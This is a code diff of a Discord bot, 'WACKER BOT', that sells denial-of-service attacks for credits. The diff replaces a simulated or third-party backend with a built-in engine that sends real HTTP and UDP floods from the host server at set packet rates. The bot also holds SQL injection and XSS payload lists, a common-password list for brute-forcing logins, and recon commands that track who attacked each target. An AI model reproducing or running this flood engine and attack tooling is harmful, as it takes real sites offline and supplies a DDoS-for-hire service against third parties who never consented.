@@ -3,10 +3,12 @@ import copy
 import json
 import logging
 import pathlib
+import random
 import re
 import socket
 import sqlite3
 import ssl
+import string
 import sys
 import threading
 import time
@@ -62,24 +64,26 @@ def e_info(t, d=None): return emb(t, d, INFOC)
 
 DEFAULTS = {
     "token": "", "owner_ids": [], "admin_role_ids": [], "access_role_ids": [],
-    "profile": "hybrid", "provider": "simulate", "provider_api_key": "",
-    "custom_api_url": "", "log_channel_id": 0, "maintenance": False,
-    "maintenance_reason": "", "author": "whitiger",
+    "access_mode": "economy", "profile": "hybrid", "log_channel_id": 0,
+    "maintenance": False, "maintenance_reason": "", "author": "whitiger",
     "brand": {"name": "WACKER BOT", "color": "#9B30FF", "footer": "by whitiger",
-              "thumbnail": "", "emoji": ""},
+              "thumbnail": ""},
+    "engine": {"max_workers": 200, "max_pps": 40000, "probe_interval": 15,
+               "probe_count": 3, "udp_payload": 1024},
     "economy": {"start_credits": 50, "invite_reward": 10, "daily_reward": 25,
                 "ipcheck_cost": 30, "portscan_cost": 15, "headers_cost": 10,
                 "dns_cost": 10, "sub_cost": 20, "tech_cost": 10, "dirs_cost": 25,
-                "ssl_cost": 15, "cors_cost": 10, "sqli_cost": 40, "xss_cost": 35,
-                "brute_cost": 60, "strike_multiplier": 2, "transfer_tax_percent": 5},
+                "ssl_cost": 15, "cors_cost": 10, "whois_cost": 10, "target_cost": 20,
+                "sqli_cost": 40, "xss_cost": 35, "brute_cost": 60,
+                "openredir_cost": 15, "methods_cost": 10, "strike_multiplier": 2,
+                "transfer_tax_percent": 5},
     "limits": {"max_concurrent_per_user": 2, "cooldown_seconds": 20, "max_duration": 600},
-    "attack": {"confirm_timeout": 60, "probe_interval": 15, "probe_count": 2},
     "modes": {
-        "low": {"cost": 5, "duration": 60, "power": "1x", "method": "UDP"},
-        "medium": {"cost": 15, "duration": 120, "power": "3x", "method": "UDP"},
-        "high": {"cost": 40, "duration": 240, "power": "8x", "method": "TCP"},
-        "nuke": {"cost": 100, "duration": 420, "power": "MAX", "method": "HTTP"},
-        "god": {"cost": 250, "duration": 600, "power": "GOD", "method": "BYPASS"},
+        "low": {"cost": 5, "duration": 60, "power": "1x", "workers": 25, "pps": 2000},
+        "medium": {"cost": 15, "duration": 120, "power": "3x", "workers": 60, "pps": 8000},
+        "high": {"cost": 40, "duration": 240, "power": "8x", "workers": 120, "pps": 20000},
+        "nuke": {"cost": 100, "duration": 420, "power": "MAX", "workers": 200, "pps": 40000},
+        "god": {"cost": 250, "duration": 600, "power": "GOD", "workers": 300, "pps": 60000},
     },
     "monitor": {"enabled": True, "interval": 30, "cpu_threshold": 85,
                 "ram_threshold": 85, "cooldown": 900},
@@ -132,6 +136,8 @@ class Config:
     def profile(self): return self._d.get("profile", "hybrid")
     @property
     def maintenance(self): return bool(self._d.get("maintenance"))
+    @property
+    def free(self): return self._d.get("access_mode") == "open"
     def mode(self, n): return self._d["modes"].get(n)
     def is_owner(self, uid): return uid in self.owner_ids
 
@@ -143,8 +149,10 @@ CREATE TABLE IF NOT EXISTS users(user_id INTEGER PRIMARY KEY, credits INTEGER NO
   invites INTEGER NOT NULL DEFAULT 0, banned INTEGER NOT NULL DEFAULT 0,
   last_daily INTEGER NOT NULL DEFAULT 0, created_at INTEGER NOT NULL DEFAULT 0);
 CREATE TABLE IF NOT EXISTS attacks(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER NOT NULL,
-  target TEXT NOT NULL, port INTEGER NOT NULL, method TEXT NOT NULL, mode TEXT NOT NULL,
-  duration INTEGER NOT NULL, cost INTEGER NOT NULL, provider TEXT NOT NULL,
+  target TEXT NOT NULL, ip TEXT NOT NULL DEFAULT '', port INTEGER NOT NULL,
+  method TEXT NOT NULL, mode TEXT NOT NULL, duration INTEGER NOT NULL, cost INTEGER NOT NULL,
+  sent INTEGER NOT NULL DEFAULT 0, failed INTEGER NOT NULL DEFAULT 0,
+  bytes INTEGER NOT NULL DEFAULT 0, verdict TEXT NOT NULL DEFAULT '',
   status TEXT NOT NULL, started_at INTEGER NOT NULL);
 CREATE TABLE IF NOT EXISTS recon(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER NOT NULL,
   kind TEXT NOT NULL, target TEXT NOT NULL, cost INTEGER NOT NULL, created_at INTEGER NOT NULL);
@@ -203,17 +211,28 @@ class DB:
     def invite(self, uid): self._x("UPDATE users SET invites=invites+1 WHERE user_id=?", (uid,))
     def top(self, n=10):
         return self.all("SELECT user_id,credits,invites FROM users ORDER BY credits DESC LIMIT ?", (n,))
-    def attack(self, uid, tgt, port, mth, mode, dur, cost, prov, status):
-        return self._x("""INSERT INTO attacks(user_id,target,port,method,mode,duration,cost,
-                        provider,status,started_at) VALUES(?,?,?,?,?,?,?,?,?,?)""",
-                       (uid, tgt, port, mth, mode, dur, cost, prov, status, int(time.time()))).lastrowid
+    def attack(self, uid, tgt, ip, port, mth, mode, dur, cost):
+        return self._x("""INSERT INTO attacks(user_id,target,ip,port,method,mode,duration,
+                        cost,status,started_at) VALUES(?,?,?,?,?,?,?,?,?,?)""",
+                       (uid, tgt, ip, port, mth, mode, dur, cost, "running",
+                        int(time.time()))).lastrowid
+    def attack_done(self, aid, sent, failed, nbytes, verdict, status):
+        self._x("""UPDATE attacks SET sent=?,failed=?,bytes=?,verdict=?,status=?
+                   WHERE id=?""", (sent, failed, nbytes, verdict, status, aid))
     def attack_status(self, aid, s): self._x("UPDATE attacks SET status=? WHERE id=?", (s, aid))
     def active(self, uid):
         r = self.one("SELECT COUNT(*) c FROM attacks WHERE user_id=? AND status='running'", (uid,))
         return int(r["c"]) if r else 0
     def atk_totals(self, uid):
         return dict(self.one("SELECT COUNT(*) t, COALESCE(SUM(cost),0) s, "
-                             "COALESCE(SUM(duration),0) d FROM attacks WHERE user_id=?", (uid,)))
+                             "COALESCE(SUM(sent),0) p FROM attacks WHERE user_id=?", (uid,)))
+    def target_history(self, host):
+        return self.all("""SELECT user_id, COUNT(*) n, MAX(started_at) last,
+                           COALESCE(SUM(sent),0) p FROM attacks
+                           WHERE target=? GROUP BY user_id ORDER BY n DESC LIMIT 15""", (host,))
+    def target_total(self, host):
+        return dict(self.one("""SELECT COUNT(*) n, COALESCE(SUM(sent),0) p,
+                                MAX(started_at) last FROM attacks WHERE target=?""", (host,)))
     def log_recon(self, uid, k, t, c):
         self._x("INSERT INTO recon(user_id,kind,target,cost,created_at) VALUES(?,?,?,?,?)",
                 (uid, k, t, c, int(time.time())))
@@ -245,10 +264,10 @@ class Economy:
     def bal(self, uid):
         self.ensure(uid)
         return self.db.bal(uid)
-    def unlimited(self, uid): return self.cfg.is_owner(uid)
+    def free(self, uid): return self.cfg.free or self.cfg.is_owner(uid)
 
     def charge(self, uid, cost):
-        if self.unlimited(uid):
+        if self.free(uid):
             return
         self.ensure(uid)
         if self.db.bal(uid) < cost:
@@ -256,7 +275,7 @@ class Economy:
         self.db.take(uid, cost)
 
     def refund(self, uid, cost):
-        if not self.unlimited(uid):
+        if not self.free(uid):
             self.db.add(uid, cost, earned=False)
 
     def grant(self, uid, n, actor=None):
@@ -283,8 +302,6 @@ HOST_RE = re.compile(r"^(?=.{1,253}$)(?!-)[A-Za-z0-9-]{1,63}(?<!-)(\.(?!-)[A-Za-
 PORTS = [21, 22, 23, 25, 53, 80, 110, 111, 135, 139, 143, 443, 445, 993, 995, 1433,
          1521, 2049, 3000, 3306, 3389, 5000, 5432, 5900, 6379, 8000, 8080, 8443,
          8888, 9000, 9200, 27017]
-METHODS = {"UDP", "TCP", "HTTP", "HTTPS", "SYN", "DNS", "NTP", "MEMCACHED", "MCBOT",
-           "CHARGEN", "CLDAP", "ASYNCH", "VSE", "CONNECTION", "BYPASS", "GAME", "VOIP"}
 UA = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36"
 
 SQL_PAYLOADS = ["'", "\"", "' OR '1'='1", "1' AND SLEEP(0)--", "' UNION SELECT NULL--",
@@ -292,33 +309,25 @@ SQL_PAYLOADS = ["'", "\"", "' OR '1'='1", "1' AND SLEEP(0)--", "' UNION SELECT N
 SQL_ERRORS = ["sql syntax", "mysql_fetch", "ora-", "postgresql", "sqlite", "unclosed quotation",
               "quoted string not properly terminated", "odbc", "microsoft ole db", "syntax error"]
 XSS_PAYLOADS = ["<script>alert(1)</script>", "\"><script>alert(1)</script>",
-                "'><svg onload=alert(1)>", "javascript:alert(1)", "\"><img src=x onerror=alert(1)>"]
+                "'><svg onload=alert(1)>", "\"><img src=x onerror=alert(1)>"]
 PATHS = ["admin", "login", "api", "backup", "config", "db", "debug", "dev", "docs", "env",
          "robots.txt", "sitemap.xml", ".git/config", ".env", "phpinfo.php", "server-status",
          "wp-admin", "wp-login.php", "uploads", "test", "tmp", "old", "assets", "static",
          "console", "actuator", "graphql", "swagger", "api/docs"]
 TECH_SIGS = {
-    "WordPress": ["wp-content", "wp-includes"],
-    "Drupal": ["sites/default", "drupal"],
-    "Joomla": ["/media/jui/", "joomla"],
-    "Shopify": ["cdn.shopify"],
-    "Cloudflare": ["cf-ray"],
-    "Nginx": ["nginx"],
-    "Apache": ["apache"],
-    "LiteSpeed": ["litespeed"],
-    "PHP": ["x-powered-by: php", "phpsessid"],
-    "ASP.NET": ["x-aspnet", "asp.net"],
-    "React": ["react", "_next/static"],
-    "Vue": ["vue.js", "data-v-"],
-    "jQuery": ["jquery"],
-    "Bootstrap": ["bootstrap.min"],
+    "WordPress": ["wp-content", "wp-includes"], "Drupal": ["sites/default"],
+    "Joomla": ["/media/jui/"], "Shopify": ["cdn.shopify"], "Cloudflare": ["cf-ray"],
+    "Nginx": ["nginx"], "Apache": ["apache"], "LiteSpeed": ["litespeed"],
+    "PHP": ["x-powered-by: php", "phpsessid"], "ASP.NET": ["x-aspnet", "asp.net"],
+    "React": ["react", "_next/static"], "Vue": ["vue.js", "data-v-"],
+    "jQuery": ["jquery"], "Bootstrap": ["bootstrap.min"],
 }
 PASSWORDS = ["123456", "password", "12345678", "qwerty", "123456789", "letmein", "admin",
              "welcome", "monkey", "1234", "sunshine", "princess", "football", "iloveyou",
              "admin123", "root", "toor", "pass", "test", "guest", "changeme", "secret",
              "Password1", "adminadmin", "abc123", "111111", "123123", "qwerty123",
              "1q2w3e4r", "dragon", "master", "shadow", "superman", "michael", "jennifer"]
-USERS = ["admin", "root", "administrator", "user", "test", "guest", "support", "webmaster"]
+USERS = ["admin", "root", "administrator", "user", "test", "guest", "support"]
 
 
 class BadTarget(Exception):
@@ -405,7 +414,7 @@ async def grab_headers(url):
     try:
         async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=12),
                                          headers={"User-Agent": UA}) as s:
-            async with s.get(url, allow_redirects=False) as r:
+            async with s.get(url, allow_redirects=False, ssl=False) as r:
                 out["status"] = r.status
                 out["headers"] = dict(r.headers)
     except Exception as exc:
@@ -417,8 +426,8 @@ async def probe_once(session, url):
     t0 = time.perf_counter()
     try:
         async with session.get(url, timeout=aiohttp.ClientTimeout(total=8),
-                               allow_redirects=True) as r:
-            await r.read(2048)
+                               allow_redirects=True, ssl=False) as r:
+            await r.read(1024)
             return True, r.status, (time.perf_counter() - t0) * 1000
     except Exception:
         return False, 0, (time.perf_counter() - t0) * 1000
@@ -434,39 +443,117 @@ def inject(url, payload):
     return urlunparse(u._replace(query=urlencode(q)))
 
 
-async def fire(session, cfg, host, port, method, dur):
-    prov = cfg.get("provider", default="simulate")
-    if prov == "simulate":
-        return True, "simulated (no packets sent)"
-    if prov == "cybermoon":
-        key = cfg.get("provider_api_key", default="")
-        if not key:
-            return False, "no API key configured - use /owner provider"
+# ---------------------------------------------------------------- engine
+class Stats:
+    __slots__ = ("sent", "ok", "failed", "bytes", "codes", "start")
+
+    def __init__(self):
+        self.sent = self.ok = self.failed = self.bytes = 0
+        self.codes = {}
+        self.start = time.time()
+
+    @property
+    def elapsed(self):
+        return max(0.0, time.time() - self.start)
+
+    def rate(self):
+        e = self.elapsed
+        return int(self.sent / e) if e > 0.5 else 0
+
+
+class UdpProto(asyncio.DatagramProtocol):
+    def __init__(self, stats):
+        self.stats = stats
+
+    def error_received(self, exc):
+        self.stats.failed += 1
+
+
+class Engine:
+    """Real traffic from this VPS. No third party."""
+
+    def __init__(self, bot):
+        self.bot, self.cfg = bot, bot.cfg
+
+    async def http_flood(self, session, url, workers, duration, stats, method="GET"):
+        deadline = time.time() + duration
+
+        async def worker():
+            while time.time() < deadline:
+                try:
+                    if method == "POST":
+                        async with session.post(url, data="w" * 64,
+                                                timeout=aiohttp.ClientTimeout(total=10),
+                                                ssl=False) as r:
+                            body = await r.read(2048)
+                    else:
+                        async with session.get(url, timeout=aiohttp.ClientTimeout(total=10),
+                                               ssl=False) as r:
+                            body = await r.read(2048)
+                    stats.sent += 1
+                    stats.bytes += len(body)
+                    stats.codes[r.status] = stats.codes.get(r.status, 0) + 1
+                    if r.status >= 500:
+                        stats.failed += 1
+                    else:
+                        stats.ok += 1
+                except Exception:
+                    stats.sent += 1
+                    stats.failed += 1
+
+        tasks = [asyncio.create_task(worker()) for _ in range(workers)]
+        await asyncio.gather(*tasks, return_exceptions=True)
+
+    async def udp_flood(self, ip, port, pps, duration, stats, size):
+        loop = asyncio.get_running_loop()
+        payload = bytes(random.getrandbits(8) for _ in range(min(size, 1400)))
         try:
-            async with session.post("https://api.cybermoon.biz/attack",
-                                    timeout=aiohttp.ClientTimeout(total=20),
-                                    json={"key": key, "host": host, "port": port,
-                                          "time": dur, "method": method}) as r:
-                text = (await r.text())[:250]
-                low = text.lower()
-                bad = r.status >= 400 or any(w in low for w in
-                                             ("error", "fail", "invalid", "limit", "expired", "denied"))
-                return not bad, text or f"HTTP {r.status}"
-        except Exception as exc:
-            return False, f"provider error: {exc}"
-    if prov == "custom":
-        tpl = cfg.get("custom_api_url", default="")
-        if not tpl:
-            return False, "no custom URL configured"
-        url = (tpl.replace("{key}", cfg.get("provider_api_key", default=""))
-                  .replace("{host}", host).replace("{port}", str(port))
-                  .replace("{time}", str(dur)).replace("{method}", method))
+            transport, _ = await loop.create_datagram_endpoint(
+                lambda: UdpProto(stats), remote_addr=(ip, port))
+        except Exception:
+            return
+        per_tick = max(1, pps // 100)
+        deadline = time.time() + duration
         try:
-            async with session.get(url, timeout=aiohttp.ClientTimeout(total=20)) as r:
-                return r.status < 400, (await r.text())[:250] or f"HTTP {r.status}"
-        except Exception as exc:
-            return False, f"custom error: {exc}"
-    return False, f"unknown provider `{prov}`"
+            while time.time() < deadline:
+                for _ in range(per_tick):
+                    transport.sendto(payload)
+                    stats.sent += 1
+                    stats.bytes += len(payload)
+                await asyncio.sleep(0.01)
+        finally:
+            transport.close()
+        stats.ok = stats.sent
+
+
+# ---------------------------------------------------------------- views
+class ConfirmView(discord.ui.View):
+    def __init__(self, cog, user, payload):
+        super().__init__(timeout=int(cog.cfg.get("engine", "confirm_timeout", default=60)) if False else 60)
+        self.cog, self.user, self.payload = cog, user, payload
+
+    async def interaction_check(self, i):
+        if i.user.id != self.user.id:
+            await i.response.send_message("Not your confirmation.", ephemeral=True)
+            return False
+        return True
+
+    @discord.ui.button(label="Confirm", style=discord.ButtonStyle.success,
+                       emoji="\N{WHITE HEAVY CHECK MARK}")
+    async def confirm(self, i, button):
+        for c in self.children:
+            c.disabled = True
+        await i.response.edit_message(view=self)
+        await self.cog.launch(i, self.payload)
+        self.stop()
+
+    @discord.ui.button(label="Cancel", style=discord.ButtonStyle.danger,
+                       emoji="\N{HEAVY MULTIPLICATION X}")
+    async def cancel(self, i, button):
+        for c in self.children:
+            c.disabled = True
+        await i.response.edit_message(embed=e_warn("Cancelled", "Nothing charged."), view=self)
+        self.stop()
 
 
 COGS = ["General", "EconomyCog", "Recon", "WebHack", "Attack", "Admin", "Owner", "Monitor", "Invites"]
@@ -492,37 +579,6 @@ def owner_only():
     return app_commands.check(pred)
 
 
-class ConfirmView(discord.ui.View):
-    def __init__(self, cog, user, payload):
-        super().__init__(timeout=int(cog.cfg.get("attack", "confirm_timeout", default=60)))
-        self.cog, self.user, self.payload = cog, user, payload
-
-    async def interaction_check(self, i):
-        if i.user.id != self.user.id:
-            await i.response.send_message("This confirmation is not yours.", ephemeral=True)
-            return False
-        return True
-
-    @discord.ui.button(label="Confirm", style=discord.ButtonStyle.success, emoji="\N{WHITE HEAVY CHECK MARK}")
-    async def confirm(self, i, button):
-        for c in self.children:
-            c.disabled = True
-        await i.response.edit_message(view=self)
-        await self.cog.launch(i, self.payload)
-        self.stop()
-
-    @discord.ui.button(label="Cancel", style=discord.ButtonStyle.danger, emoji="\N{HEAVY MULTIPLICATION X}")
-    async def cancel(self, i, button):
-        for c in self.children:
-            c.disabled = True
-        await i.response.edit_message(embed=e_warn("Cancelled", "Nothing was charged."), view=self)
-        self.stop()
-
-    async def on_timeout(self):
-        for c in self.children:
-            c.disabled = True
-
-
 class Wacker(commands.Bot):
     def __init__(self):
         intents = discord.Intents.default()
@@ -533,12 +589,14 @@ class Wacker(commands.Bot):
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         self.db = DB(DATA_DIR / "wacker.db")
         self.economy = Economy(self)
+        self.engine = Engine(self)
         self.session = None
         self.cd = {}
         self.tasks_map = {}
 
     async def setup_hook(self):
-        self.session = aiohttp.ClientSession(headers={"User-Agent": UA},
+        connector = aiohttp.TCPConnector(limit=0, ttl_dns_cache=300, ssl=False)
+        self.session = aiohttp.ClientSession(connector=connector, headers={"User-Agent": UA},
                                              timeout=aiohttp.ClientTimeout(total=25))
         self.tree.interaction_check = self.gcheck
         self.tree.on_error = self.on_err
@@ -560,7 +618,7 @@ class Wacker(commands.Bot):
             try:
                 u = self.get_user(oid) or await self.fetch_user(oid)
                 await u.send(embed=e_ok(f"{bname()} online",
-                                        f"profile `{self.cfg.profile}` · provider `{self.cfg.get('provider')}`"))
+                                        f"mode `{self.cfg.get('access_mode')}` · no API needed"))
             except Exception:
                 pass
 
@@ -579,12 +637,12 @@ class Wacker(commands.Bot):
             return False
         if self.cfg.maintenance and name not in EXEMPT_MAINT and not self.cfg.is_owner(i.user.id):
             await i.response.send_message(embed=e_warn(
-                "Maintenance mode", self.cfg.get("maintenance_reason", default="") or "be right back"),
+                "Maintenance", self.cfg.get("maintenance_reason", default="") or "back soon"),
                 ephemeral=True)
             return False
         if i.guild and name not in EXEMPT_ROLE and not self.has_access(i.user):
             await i.response.send_message(embed=e_err(
-                "Access denied", "You need the access role. Ask an admin."), ephemeral=True)
+                "Access denied", "You need the access role."), ephemeral=True)
             return False
         if i.guild:
             row = self.db.user(i.user.id)
@@ -596,10 +654,10 @@ class Wacker(commands.Bot):
     async def on_err(self, i, error):
         if isinstance(error, NoCredits):
             e = e_err("Not enough credits",
-                      f"This costs **{error.cost}**. You have **{error.bal}**.\n"
-                      f"Use `/daily`, invite people, or ask an admin for a top-up.")
+                      f"Costs **{error.cost}**. You have **{error.bal}**.\n"
+                      f"Use `/daily`, invite people, or ask an admin.")
         elif isinstance(error, app_commands.CommandOnCooldown):
-            e = e_warn("Slow down", f"Try again in `{error.retry_after:.1f}s`.")
+            e = e_warn("Slow down", f"`{error.retry_after:.1f}s`.")
         elif isinstance(error, app_commands.CheckFailure):
             e = e_err("Not allowed", str(error) or "check failed")
         else:
@@ -627,76 +685,71 @@ class General(commands.Cog):
 
     @app_commands.command(name="about", description="What this bot is and who made it")
     async def about(self, i):
-        e = emb(f"{bname()}",
-                f"A self-hosted attack and recon panel.\n\n"
-                f"**Made by {self.cfg.get('author', default='whitiger')}**\n"
-                f"Profile: `{self.cfg.profile}`\n"
-                f"Backend: `{self.cfg.get('provider')}`\n"
-                f"Slash commands: `{len(self.bot.tree.get_commands())}`")
-        e.add_field(name="Credits are fictional", inline=False,
-                    value="They cost nothing and are worth nothing. They only exist to stop one person hogging the bot.")
+        e = emb(bname(), f"Self-hosted attack and recon panel.\n**Made by {self.cfg.get('author')}**")
+        e.add_field(name="Runs on", value="Your own VPS. No API key, no third party.")
+        e.add_field(name="Mode", value=f"`{self.cfg.get('access_mode')}`")
         await i.response.send_message(embed=e, ephemeral=True)
 
     @app_commands.command(name="setup", description="Checklist if something is not working")
     async def setup_cmd(self, i):
-        checks = []
-        checks.append(("Bot token", bool(self.cfg.token), "in config.json"))
-        checks.append(("Backend configured", self.cfg.get("provider") != "simulate"
-                       or bool(self.cfg.get("provider_api_key")), "run /owner provider"))
-        checks.append(("Access role set", bool(self.cfg.access_role_ids) or self.cfg.is_owner(i.user.id),
-                       "run /owner setrole"))
-        checks.append(("Invite tracking", self.bot.get_guild(i.guild_id) is not None
-                       and i.guild.me.guild_permissions.manage_guild if i.guild else False,
-                       "give the bot Manage Server"))
-        checks.append(("Bot role above access role", bool(self.cfg.access_role_ids),
-                       "drag the bot role higher in Server Settings > Roles"))
-        lines = [f"{'\N{WHITE HEAVY CHECK MARK}' if ok else '\N{HEAVY MULTIPLICATION X}'} **{name}**"
-                 + ("" if ok else f" — {hint}") for name, ok, hint in checks]
+        rows = [
+            ("Bot token", bool(self.cfg.token), "rerun install.sh"),
+            ("Access role", bool(self.cfg.access_role_ids) or self.cfg.is_owner(i.user.id),
+             "run /owner setrole"),
+            ("Bot has Manage Server", bool(i.guild and i.guild.me.guild_permissions.manage_guild),
+             "give the bot Manage Server"),
+            ("Bot role above access role", bool(self.cfg.access_role_ids),
+             "drag the bot role higher in Server Settings > Roles"),
+        ]
+        lines = [f"{'\N{WHITE HEAVY CHECK MARK}' if ok else '\N{HEAVY MULTIPLICATION X}'} **{n}**"
+                 + ("" if ok else f" — {h}") for n, ok, h in rows]
         await i.response.send_message(embed=emb("Setup checklist", "\n".join(lines)), ephemeral=True)
 
     @app_commands.command(name="help", description="Every command, explained simply")
     async def help(self, i):
         eco = self.cfg.get("economy", default={})
+        free = self.cfg.free
         e = emb(f"{bname()} — help",
-                f"Backend `{self.cfg.get('provider')}` · made by {self.cfg.get('author', default='whitiger')}\n"
-                "Owners never pay. Everything else costs credits.")
+                f"Mode `{self.cfg.get('access_mode')}` · attacks come straight from this VPS.")
         e.add_field(name="Attack", inline=False, value=(
-            "`/ddos` — hit a website. You get a Confirm button before anything is charged.\n"
-            "`/strike` — hit every IP the site has, at once (double price).\n"
-            "`/status` `/cancel` — see or stop your running attacks."))
-        modes = self.cfg.get("modes", default={}) or {}
+            "`/ddos` — hit a target. Confirm button first, nothing charged before you press it.\n"
+            "`/strike` — hit every IP at once (double price).\n"
+            "`/status` `/cancel` — see or stop your attacks."))
         e.add_field(name="Power levels", inline=False, value="\n".join(
-            f"`{n}` — {d.get('cost')} credits, {d.get('duration')}s, power {d.get('power')}"
-            for n, d in modes.items()) or "—")
+            f"`{n}` — {d.get('cost')} cr, {d.get('duration')}s, {d.get('workers')} workers"
+            for n, d in (self.cfg.get("modes", default={}) or {}).items()) or "—")
         e.add_field(name="Website hacking", inline=False, value=(
-            f"`/web sqli` {eco.get('sqli_cost')} — look for SQL injection holes\n"
-            f"`/web xss` {eco.get('xss_cost')} — look for cross-site scripting holes\n"
-            f"`/web brute` {eco.get('brute_cost')} — guess a login password"))
+            f"`/web sqli` {eco.get('sqli_cost')} · `/web xss` {eco.get('xss_cost')} · "
+            f"`/web brute` {eco.get('brute_cost')}\n"
+            f"`/web openredir` {eco.get('openredir_cost')} · `/web methods` {eco.get('methods_cost')}"))
         e.add_field(name="Recon", inline=False, value=(
+            f"`/recon target` {eco.get('target_cost')} — everything about a site + who attacked it\n"
             f"`/recon ip` {eco.get('ipcheck_cost')} · `/recon ports` {eco.get('portscan_cost')} · "
             f"`/recon headers` {eco.get('headers_cost')}\n"
             f"`/recon dns` {eco.get('dns_cost')} · `/recon subs` {eco.get('sub_cost')} · "
             f"`/recon tech` {eco.get('tech_cost')}\n"
             f"`/recon dirs` {eco.get('dirs_cost')} · `/recon ssl` {eco.get('ssl_cost')} · "
-            f"`/recon cors` {eco.get('cors_cost')}"))
-        e.add_field(name="Money", inline=False, value=(
-            f"`/balance` `/daily` (+{eco.get('daily_reward')}) `/transfer` `/invites` `/leaderboard`\n"
-            f"Invite a real person → +{eco.get('invite_reward')} credits automatically"))
+            f"`/recon cors` {eco.get('cors_cost')} · `/recon whois` {eco.get('whois_cost')}"))
+        if not free:
+            e.add_field(name="Money", inline=False, value=(
+                f"`/balance` `/daily` (+{eco.get('daily_reward')}) `/transfer` `/invites`\n"
+                f"invite a person → +{eco.get('invite_reward')} credits"))
         e.add_field(name="Admin", inline=False, value="`/credits` `/audit` `/userinfo` `/blacklist`")
         e.add_field(name="Owner", inline=False, value=(
-            "`/owner brand` — change the bot's name, colour, logo\n"
-            "`/owner maintenance` `/owner emergency` `/owner provider` `/owner setrole` `/owner reload`"))
+            "`/owner brand` `/owner mode` `/owner maintenance` `/owner emergency` "
+            "`/owner setrole` `/owner limits` `/owner reload`"))
         await i.response.send_message(embed=e, ephemeral=True)
 
     @app_commands.command(name="stats", description="Bot and server statistics")
     async def stats(self, i):
         m = psutil.virtual_memory()
-        u = self.bot.db.one("SELECT COUNT(*) u, COALESCE(SUM(credits),0) p FROM users")
-        a = self.bot.db.one("SELECT COUNT(*) c FROM attacks")
+        u = self.bot.db.one("SELECT COUNT(*) u FROM users")
+        a = self.bot.db.one("SELECT COUNT(*) c, COALESCE(SUM(sent),0) p FROM attacks")
         e = emb("Statistics")
         e.add_field(name="Servers", value=len(self.bot.guilds))
         e.add_field(name="Users", value=u["u"])
         e.add_field(name="Attacks", value=a["c"])
+        e.add_field(name="Packets sent", value=f"{a['p']:,}")
         e.add_field(name="CPU", value=f"{psutil.cpu_percent(interval=0.3):.1f}%")
         e.add_field(name="RAM", value=f"{m.percent:.1f}%")
         e.add_field(name="Uptime", value=f"{int(time.time() - self.t0)}s")
@@ -711,26 +764,30 @@ class EconomyCog(commands.Cog):
     async def balance(self, i, member: discord.Member | None = None):
         t = member or i.user
         row = self.bot.db.user(t.id)
-        s = " · unlimited" if self.cfg.is_owner(t.id) else ""
+        s = " · unlimited" if self.bot.economy.free(t.id) else ""
         await i.response.send_message(embed=emb(f"Balance — {t.display_name}",
             f"**{self.bot.economy.bal(t.id)}**{s}\ninvites `{row['invites'] if row else 0}`"),
             ephemeral=True)
 
     @app_commands.command(name="daily", description="Free credits, once a day")
     async def daily(self, i):
+        if self.cfg.free:
+            await i.response.send_message(embed=e_info("Not needed", "This server runs without credits."),
+                                          ephemeral=True)
+            return
         self.bot.economy.ensure(i.user.id)
         row = self.bot.db.user(i.user.id)
         left = 86400 - (int(time.time()) - int(row["last_daily"]))
         if left > 0:
             await i.response.send_message(embed=e_warn("Already claimed",
-                f"`{left // 3600}h {left % 3600 // 60}m` left"), ephemeral=True)
+                f"`{left // 3600}h {left % 3600 // 60}m`"), ephemeral=True)
             return
         r = int(self.cfg.get("economy", "daily_reward", default=25))
         self.bot.db.daily(i.user.id)
         self.bot.economy.grant(i.user.id, r)
         await i.response.send_message(embed=e_ok("Claimed", f"+**{r}** credits"))
 
-    @app_commands.command(name="transfer", description="Give credits to someone else")
+    @app_commands.command(name="transfer", description="Give credits to someone")
     async def transfer(self, i, member: discord.Member, amount: app_commands.Range[int, 1, 100000]):
         if member.id == i.user.id or member.bot:
             await i.response.send_message(embed=e_err("Pick a real person, not you or a bot"),
@@ -747,7 +804,7 @@ class EconomyCog(commands.Cog):
     async def invites(self, i):
         row = self.bot.db.user(i.user.id)
         await i.response.send_message(embed=emb("Invites",
-            f"**{row['invites'] if row else 0}** people · {self.cfg.get('economy', 'invite_reward')} credits each"),
+            f"**{row['invites'] if row else 0}** · {self.cfg.get('economy', 'invite_reward')} credits each"),
             ephemeral=True)
 
     @app_commands.command(name="leaderboard", description="Richest users")
@@ -771,7 +828,46 @@ class Recon(commands.Cog):
 
     grp = app_commands.Group(name="recon", description="Look at a target without hitting it")
 
-    @grp.command(name="ip", description="Turn a domain into IP addresses and location")
+    @grp.command(name="target", description="Everything about a site, plus who attacked it")
+    async def target(self, i, host: str):
+        await i.response.defer()
+        try:
+            h, _ = parse_target(host)
+        except BadTarget as exc:
+            await i.followup.send(embed=e_err("Bad target", str(exc)))
+            return
+        cost = await self.pay(i, "target_cost")
+        self.bot.db.log_recon(i.user.id, "target", h, cost)
+
+        try:
+            ips = await resolve(h)
+        except BadTarget as exc:
+            await i.followup.send(embed=e_err("DNS failed", str(exc)))
+            return
+        data = await geo(self.bot.session, ips)
+        hist = self.bot.db.target_history(h)
+        total = self.bot.db.target_total(h)
+
+        e = emb(f"Target — {h}", f"`{cost}` credits")
+        e.add_field(name="IPs", value="\n".join(f"`{x}`" for x in ips[:10]), inline=False)
+        for d in data[:2]:
+            if d.get("status") == "success":
+                e.add_field(name=d.get("query", "?"), inline=False, value=(
+                    f"{d.get('country', '?')} / {d.get('city', '?')}\n"
+                    f"ISP `{d.get('isp', '?')}`\nAS `{d.get('as', '?')}`"))
+        e.add_field(name="Times attacked here", value=f"`{total['n'] or 0}`")
+        e.add_field(name="Packets thrown at it", value=f"`{total['p'] or 0:,}`")
+        if total["last"]:
+            e.add_field(name="Last attack", value=f"<t:{int(total['last'])}:R>")
+        if hist:
+            e.add_field(name="Who attacked it", inline=False, value="\n".join(
+                f"<@{r['user_id']}> — {r['n']}x, {r['p']:,} packets, <t:{int(r['last'])}:R>"
+                for r in hist[:8]))
+        else:
+            e.add_field(name="Who attacked it", value="nobody yet", inline=False)
+        await i.followup.send(embed=e)
+
+    @grp.command(name="ip", description="Turn a domain into IPs and location")
     async def ip(self, i, target: str):
         await i.response.defer()
         try:
@@ -828,7 +924,6 @@ class Recon(commands.Cog):
         e = emb(f"Headers — {r['url']}", f"status `{r['status']}`")
